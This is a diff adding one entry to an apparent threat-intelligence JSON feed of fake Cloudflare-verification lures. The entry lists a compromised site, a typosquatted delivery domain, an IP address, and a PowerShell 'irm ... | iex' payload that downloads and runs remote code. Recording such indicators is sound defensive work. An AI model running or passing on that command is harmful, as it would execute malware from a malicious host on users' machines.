@@ -292,5 +292,24 @@
     ],
     "ReportId": "cmxj0rkcs05p30omll6ni6z5f",
     "ScannedAt": "2026-12-11T13:26:10.470000+00:00"
+  },
+  {
+    "UrlDomain": "manlyglow.com",
+    "DeliveryUrl": [
+      "cloflare-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://cloflare-codes.beer/86f67f4476559a26"
+    ],
+    "IP": [
+      "66.96.147.113"
+    ],
+    "Related": [],
+    "Payload": "irm 'cloflare-codes.beer/86f67f4476559a26'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloflare-codes.beer/86f67f4476559a26"
+    ],
+    "ReportId": "cmxj2j63305sq0omlor386fob",
+    "ScannedAt": "2026-12-11T14:15:37.895000+00:00"
   }
 ]
